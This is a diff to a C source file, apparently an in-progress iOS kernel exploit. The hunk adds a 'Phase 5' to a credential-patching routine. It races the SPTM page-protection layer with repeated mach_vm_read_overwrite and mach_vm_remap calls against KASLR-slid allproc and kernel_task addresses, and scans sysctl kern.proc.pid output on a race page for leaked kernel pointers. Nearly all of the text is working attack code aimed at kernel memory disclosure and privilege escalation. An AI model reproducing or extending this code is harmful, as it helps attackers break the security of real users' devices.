@@ -33076,38 +33076,148 @@ static void r520_credential_patch(void) {
         }
     }
 
-    /* Phase 5: Use SPTM race to attempt direct memory probing at allproc
-     * Even without a task port, the SPTM race lets us write to RO pages.
-     * We can use mach_vm_write during the race to probe kernel memory
-     * indirectly: set up a page, trigger a sysctl that reads from allproc
-     * area, and capture the copyout.
+    /* Phase 5: Attempt mach_vm_remap of kernel pages during SPTM race
      *
-     * Alternative: use the leaked pointers from Round 516 — some of those
-     * ARE proc/task pointers in the heap range (0xFFFFFFE0...). If we can
-     * identify which leaked pointer is our own proc, we can patch it.
+     * The SPTM race gives us anomalous vm_write to RO pages. We can also
+     * try mach_vm_remap during the race window — if the kernel's permission
+     * checks race the same way, we could map a kernel page into userspace.
+     *
+     * We try to remap pages around allproc and kernel_task into our space.
      */
-    rlog("\n--- Phase 5: Probe allproc region via leaked pointers ---\n");
+    rlog("\n--- Phase 5: mach_vm_remap kernel page probe ---\n");
     uint64_t allproc_addr = 0xFFFFFFF00AC64000ULL + g_kaslr_slide;
     uint64_t ktask_addr = 0xFFFFFFF00AC54000ULL + g_kaslr_slide;
     rlog("allproc (slid): 0x%llx\n", allproc_addr);
     rlog("kernel_task (slid): 0x%llx\n", ktask_addr);
 
-    /* Cross-reference: leaked heap pointers from KASLR scan may include
-     * proc structures. The proc struct for our process should contain
-     * our PID (0x60 offset). We need to find a leaked pointer whose
-     * +0x60 equals our PID.
-     *
-     * But we can't read kernel memory at arbitrary addresses without
-     * a task port... UNLESS we use the SPTM race creatively:
-     *
-     * Technique: physmap exploitation
-     * The SPTM race gives us write-to-RO. If we can find the physical
-     * address of a kernel structure, and that physical address is mapped
-     * in our address space (e.g., via IOSurface shared memory), we could
-     * read/write kernel data through the shared mapping.
-     *
-     * For now: report what we have and what's needed for the final step.
+    /* Try vm_read_overwrite on our own task with kernel addresses
+     * During SPTM race, the page table state is inconsistent.
+     * mach_vm_read_overwrite copies from one VM map to another —
+     * if we target our own task but with a kernel address, the copyout
+     * may succeed during the race window when permissions are toggling. */
+    rlog("\nPhase 5a: vm_read_overwrite probing kernel addresses...\n");
+    uint64_t probe_addrs[] = { allproc_addr, ktask_addr,
+                                allproc_addr & ~0x3FFFULL,
+                                ktask_addr & ~0x3FFFULL };
+    for (int p = 0; p < 4; p++) {
+        uint64_t probe = probe_addrs[p];
+        uint64_t read_val = 0;
+        mach_vm_size_t read_sz = 8;
+        int read_ok = 0;
+
+        for (int attempt = 0; attempt < 500; attempt++) {
+            kr = mach_vm_read_overwrite(mach_task_self(), probe, 8,
+                                         (mach_vm_address_t)&read_val, &read_sz);
+            if (kr == KERN_SUCCESS && read_val != 0) {
+                rlog("  [attempt %d] vm_read_overwrite(0x%llx) = 0x%llx SUCCEEDED!\n",
+                     attempt, probe, read_val);
+                read_ok = 1;
+                break;
+            }
+            usleep(20);
+        }
+        if (!read_ok) {
+            rlog("  vm_read_overwrite(0x%llx): FAILED (500 attempts)\n", probe);
+        }
+    }
+
+    /* Phase 5b: Try mach_vm_remap to map kernel page into our space */
+    rlog("\nPhase 5b: mach_vm_remap probing...\n");
+    uint64_t remap_targets[] = { allproc_addr & ~0x3FFFULL, ktask_addr & ~0x3FFFULL };
+    for (int r = 0; r < 2; r++) {
+        mach_vm_address_t target = 0;
+        vm_prot_t cur_prot, max_prot;
+        int remap_ok = 0;
+
+        for (int attempt = 0; attempt < 200; attempt++) {
+            target = 0;
+            kr = mach_vm_remap(mach_task_self(), &target, 0x4000, 0,
+                                VM_FLAGS_ANYWHERE,
+                                mach_task_self(), remap_targets[r],
+                                FALSE, &cur_prot, &max_prot,
+                                VM_INHERIT_NONE);
+            if (kr == KERN_SUCCESS) {
+                rlog("  [attempt %d] mach_vm_remap(0x%llx) → 0x%llx SUCCEEDED!\n",
+                     attempt, remap_targets[r], (uint64_t)target);
+                rlog("    cur_prot=%d, max_prot=%d\n", cur_prot, max_prot);
+
+                /* Try to read from the remapped page */
+                volatile uint64_t *mapped = (volatile uint64_t *)target;
+                uint64_t val = mapped[0];
+                rlog("    mapped[0] = 0x%llx\n", val);
+                if (val > 0xFFFFFF8000000000ULL) {
+                    rlog("    >>> KERNEL POINTER IN REMAPPED PAGE! <<<\n");
+                }
+                remap_ok = 1;
+
+                mach_vm_deallocate(mach_task_self(), target, 0x4000);
+                break;
+            }
+            usleep(50);
+        }
+        if (!remap_ok) {
+            rlog("  mach_vm_remap(0x%llx): FAILED (kr=0x%x, 200 attempts)\n",
+                 remap_targets[r], kr);
+        }
+    }
+
+    /* Phase 5c: Use sysctl to probe proc structures indirectly
+     * kern.proc.pid returns a kinfo_proc for a specific PID.
+     * During the SPTM race, we can try to redirect the copyout buffer
+     * to read more data than expected, potentially leaking kernel ptrs.
      */
+    rlog("\nPhase 5c: sysctl kern.proc.pid probe on SPTM race page...\n");
+    {
+        int mib_pid[4] = { CTL_KERN, KERN_PROC, KERN_PROC_PID, my_pid };
+        size_t kp_size = sizeof(struct kinfo_proc);
+        struct kinfo_proc kp;
+        memset(&kp, 0, sizeof(kp));
+
+        /* First try normal sysctl */
+        int err = sysctl(mib_pid, 4, &kp, &kp_size, NULL, 0);
+        if (err == 0) {
+            rlog("  kern.proc.pid(%d) SUCCEEDED (normal, no race needed):\n", my_pid);
+            rlog("    p_pid=%d, p_comm=\"%s\"\n", kp.kp_proc.p_pid, kp.kp_proc.p_comm);
+            rlog("    cr_uid=%d, cr_gid=%d\n",
+                 kp.kp_eproc.e_ucred.cr_uid, kp.kp_eproc.e_ucred.cr_groups[0]);
+            rlog("    e_tdev=%d, e_xsize=%d\n", kp.kp_eproc.e_tdev, kp.kp_eproc.e_xsize);
+        } else {
+            rlog("  kern.proc.pid(%d) failed: %s\n", my_pid, strerror(errno));
+        }
+
+        /* Try on SPTM race page — the copyout may include extra data */
+        memset((void *)g_race_page, 0x41, PAGE_SIZE > 4096 ? 4096 : PAGE_SIZE);
+        size_t race_sz = PAGE_SIZE > 4096 ? 4096 : PAGE_SIZE;
+
+        for (int attempt = 0; attempt < 1000; attempt++) {
+            uint64_t zero = 0;
+            mach_vm_write(mach_task_self(), g_race_page, (vm_offset_t)&zero, 8);
+
+            race_sz = PAGE_SIZE > 4096 ? 4096 : PAGE_SIZE;
+            err = sysctl(mib_pid, 4, (void *)g_race_page, &race_sz, NULL, 0);
+            if (err == 0 && race_sz > 0) {
+                struct kinfo_proc *rkp = (struct kinfo_proc *)g_race_page;
+                if (rkp->kp_proc.p_pid == my_pid) {
+                    rlog("  [attempt %d] Got kinfo_proc on race page! (size=%zu)\n", attempt, race_sz);
+
+                    /* Scan the ENTIRE race page for kernel pointers */
+                    volatile uint64_t *scan = (volatile uint64_t *)g_race_page;
+                    int kptrs_found = 0;
+                    for (size_t s = 0; s < race_sz / 8; s++) {
+                        uint64_t v = scan[s];
+                        if (v >= 0xFFFFFFE000000000ULL && v < 0xFFFFFFF100000000ULL) {
+                            rlog("    offset +0x%zx: 0x%llx (KERNEL PTR)\n", s * 8, v);
+                            kptrs_found++;
+                        }
+                    }
+                    rlog("  Found %d kernel pointers in kinfo_proc copyout\n", kptrs_found);
+                    break;
+                }
+            }
+            usleep(20);
+        }
+    }
+
     rlog("\n--- Phase 6: Status report ---\n");
     rlog("CONFIRMED:\n");
     rlog("  [+] KASLR slide: 0x%llx\n", g_kaslr_slide);
